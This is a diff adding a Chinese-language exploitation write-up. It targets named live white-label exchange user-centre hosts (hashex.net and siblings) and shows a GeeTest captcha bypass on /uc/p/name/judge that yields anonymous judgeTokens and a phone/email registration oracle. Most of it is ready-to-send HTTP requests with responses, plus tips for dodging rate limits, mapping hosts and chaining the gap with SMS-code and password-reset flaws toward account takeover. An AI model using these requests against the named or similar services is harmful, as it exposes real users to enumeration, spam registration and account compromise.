@@ -1,0 +1,199 @@
+# hashex/Tebbit 白标用户中心 /uc/p/name/judge 不校验 GeeTest → 匿名签发 judgeToken + 账号枚举
+
+## 1. 前置条件
+
+- 目标：hashex 品牌白标（Tebbit 同构用户中心，Spring Cloud 网关前置）。已确认漏挂宿主：`line0508.hashex.net`、`www.hashex.net`
+- 公共头：`platform: web`（缺了会被网关拦）
+- 无需账号、Cookie、Authorization、token，也无需任何 GeeTest 解算结果
+- 请求串行、间隔 ≥1.7s
+
+## 2. 复现链（4 步，每步都带判据）
+
+### Step 0 确认 GeeTest 已部署（排除「根本没接验证码服务」）
+
+```http
+GET /uc/p/gt/init?graphicType=GEETEST HTTP/1.1
+Host: line0508.hashex.net
+platform: web
+```
+
+```http
+HTTP/1.1 200
+{"code":0,"msg":"success","data":{"new_captcha":true,"gt":"a95c0bd8f4b06f3509bdc467c1a5c9b4","type":"geetest"}}
+```
+
+判据：拿到 32 位 `gt` 即证明 GeeTest 已接入。没有 `gt` 就别继续，先查是不是别的风控方案。
+
+### Step 1 核心证据：不带 geetest 四字段直接拿 judgeToken
+
+```http
+GET /uc/p/name/judge?userName=13000000000&countryCode=86 HTTP/1.1
+Host: line0508.hashex.net
+platform: web
+```
+
+```http
+HTTP/1.1 200
+{"code":0,"msg":"success","data":{"judgeToken":"97895813-5cc3-4d69-bc58-c94580175a31","exist":true}}
+```
+
+请求里没有任何 `geetest` / `lot_number` / `captcha_output` / `pass_token` / `gen_time`。
+`exist:true` 直接说明该手机号已注册。
+
+### Step 1b 账号存在性 oracle（稳定）
+
+```http
+GET /uc/p/name/judge?userName=19993288741&countryCode=86 HTTP/1.1
+Host: line0508.hashex.net
+platform: web
+```
+
+```http
+HTTP/1.1 200
+{"code":0,"msg":"success","data":{"judgeToken":"69e48f3b-4daf-43e7-83a5-60b2928fe448","exist":false}}
+```
+
+已注册 13000000000 → true；19993288741、13000000003、`<mailbox>@gmail.com` → false。
+匿名者可按号段/邮箱批量判定注册状态，无 GeeTest、无凭据；每次请求还会顺带签发一个 judgeToken。
+
+### Step 2 对照：同族其它宿主同请求被硬门拦截
+
+同一请求打同批三台白标宿主（`www.mg250.net` 与两个 punycode 宿主）：
+
+```http
+HTTP/1.1 200
+{"code":-1,"msg":"Please click to complete the verification","data":null}
+```
+
+三台一致 73B。四台的 `/uc/p/gt/init` 都正常下发 `gt`（line0508 的 gt 与其余三台不同）。
+→ 排除「接口设计上就不校验」，坐实是 line0508 这一台部署漏挂。
+
+### Step 3 影响上限：judgeToken 被接受，但短信码层真校验
+
+```http
+POST /uc/p/register HTTP/1.1
+Host: line0508.hashex.net
+platform: web
+Content-Type: application/x-www-form-urlencoded
+
+username=19660592617&telCountryCode=86&password=<RSA 117B 分段 PKCS1v15+base64 逗号密文>&verifyCode=123456&judgeToken=06198080-1944-481e-a3a4-f482466a0fdc
+```
+
+```http
+HTTP/1.1 200
+{"code":-1,"msg":"Verification of code fails","data":null}
+```
+
+`verifyCode=000000` 同形，均 58B。说明 judgeToken 已通过前置、请求进入注册业务层，卡在短信码校验。
+→ 本缺口单独不足以建号，定级 **low**（滑块前置被清零 + 自带账号枚举，但不构成建号链）。
+
+## 3. 关键参数说明
+
+- **密码字段**：前端 RSA 公钥（从 `main.<hash>.chunk.js` 提取），PKCS1v15 填充；明文长度 >117 字节需按 117 字节分段，各段 base64 后用英文逗号拼接。
+- **countryCode / telCountryCode**：纯数字国家码（本例 86）。
+- **判据硬线**：`code=0` + `judgeToken` 才算命中；`code=-1` + "Please click to complete the verification" 是已挂 GeeTest 的正常表现，属于不成立。
+
+## 4. 失败时的常见原因
+
+| 现象 | 原因 |
+|---|---|
+| 403 / 空响应 | 缺 `platform: web` 头 |
+| invalid username 类报错 | userName 格式不符（号段/长度）或用了 JSON body，应用 form |
+| 73B 提示点击验证 | 该台已正确挂 GeeTest，别硬推 |
+| 请求异常/限流文案 | 间隔太密（<1.7s），网关节流；限流文案与真实校验结果脱钩 |
+| gt/init 拿不到 gt | 该部署未接 GeeTest，本缺口无从谈起 |
+| 120B「Verification timeout」 | judgeToken 与签发宿主不匹配（跨宿主投递），见第 6 节 |
+
+## 5. 组合价值
+
+judgeToken 是注册/登录/找回链的**前置票据**。本缺口把滑块成本降到 0，后续攻击成本只与短信码层绑定。
+与同产品族的发码缺口（`/uc/u/verify/code` 登录态任意号码发码、`/uc/p/reset/*` 免码改密）组合时，才从「low 侦察型缺口」升格为建号/接管链的一环。
+
+## 6. 边界与已证否（negative，别再试）
+
+### 6.1 跨宿主 token 不可复用
+
+把 line0508 签发的 judgeToken 投到 aeget 生产源站（`47.237.193.252` + `Host: aeget.com`）：
+
+```http
+POST /uc/p/register HTTP/1.1
+Host: aeget.com
+platform: web
+Content-Type: application/x-www-form-urlencoded
+
+username=19597095882&telCountryCode=86&password=<RSA 密文>&verifyCode=123456&judgeToken=ce8a713d-3504-4dbc-ac54-9a81384b30cd
+```
+
+```http
+HTTP/1.1 200
+{"code":-1,"msg":"Verification timeout, click Cancel to fill in the information again on the previous page","data":null}
+```
+
+`/uc/p/login/first` 同形，均 120B；用随机 UUID 做对照同为 120B。
+→ judgeToken 与服务端签发宿主/后端强绑定，**不能拿 A 宿主的缺口去绕 B 宿主的生产 GeeTest**。要打哪个宿主就在哪个宿主上做 judge。
+
+### 6.2 登录面不受 judge 缺失影响
+
+同宿主 `/uc/p/login/first` 本身就不要求 judgeToken：不存在的号 19399231027 不带 token 也回 62B
+`{"code":-1,"msg":"username and password is error"}`。登录口的探测/爆破判断不要以 judgeToken 为前提。
+
+### 6.3 上限
+
+注册短信码为真校验（123456 / 000000 一致失败）；没有可控手机号时无法完成建号，也就拿不到 JWT/会话。
+本缺口的终点是「匿名判定账号是否注册 + 拆掉注册滑块」，不是 RCE、不是越权。
+
+## 7. 部署面：同品牌多宿主配置漂移（2026-11-02 第二例确认）
+
+第二台漏挂宿主 `www.hashex.net`，完整三态验证：
+
+```http
+GET /uc/p/name/judge?userName=19993388741&countryCode=86 HTTP/1.1
+Host: www.hashex.net
+User-Agent: Mozilla/5.0
+```
+
+```http
+HTTP/1.1 200, Content-Length: 101
+{"code":0,"msg":"success","data":{"judgeToken":"<uuid>","exist":false}}
+```
+
+```http
+GET /uc/p/gt/init?graphicType=GEETEST HTTP/1.1
+Host: www.hashex.net
+```
+
+```http
+HTTP/1.1 200, 111B
+{"code":0,"data":{"new_captcha":true,"gt":"a95c0bd8f4b06f3509bdc467c1a5c9b4","type":"geetest"}}
+```
+
+同 gt 与 line0508 一致 → 同一 GeeTest 应用键，说明两站同源同版本，差异纯在部署配置。
+
+对照（同请求打到其它白标宿主）：
+
+| 宿主 | judge（无 geetest 字段） | 结论 |
+|---|---|---|
+| line0508.hashex.net | 200 / 101B `code:0` + judgeToken | 漏挂（首例） |
+| www.hashex.net | 200 / 101B `code:0` + judgeToken | 漏挂（第二例） |
+| www.megabit.vip | 200 / 73B `Please click to complete the verification` | 正常 |
+| www.mg250.net | 200 / 73B 同上 | 正常 |
+| www.mgbx.com | 200 / 73B 同上 | 正常 |
+
+注册层复测（www.hashex.net，judgeToken 原样带回）：
+
+```http
+POST /uc/p/register HTTP/1.1
+Host: www.hashex.net
+Content-Type: application/x-www-form-urlencoded
+
+username=19993388741&telCountryCode=86&password=<117B 分段 PKCS1v15+base64 逗号密文>&verifyCode=123456&judgeToken=<上一步 uuid>
+```
+
+```http
+HTTP/1.1 200, 58B
+{"code":-1,"msg":"Verification of code fails"}
+```
+
+`verifyCode=000000` 同形，均 58B → 与 line0508 行为完全一致，缺口止于滑块前置。
+
+**测绘结论**：同品牌同 gt 下 2 漏 3 不漏，是部署级配置漂移而非接口设计。资产测绘时必须逐台打 `/uc/p/name/judge`：一台命中不能推全族命中，一台 73B 也不能推全族都做了校验。
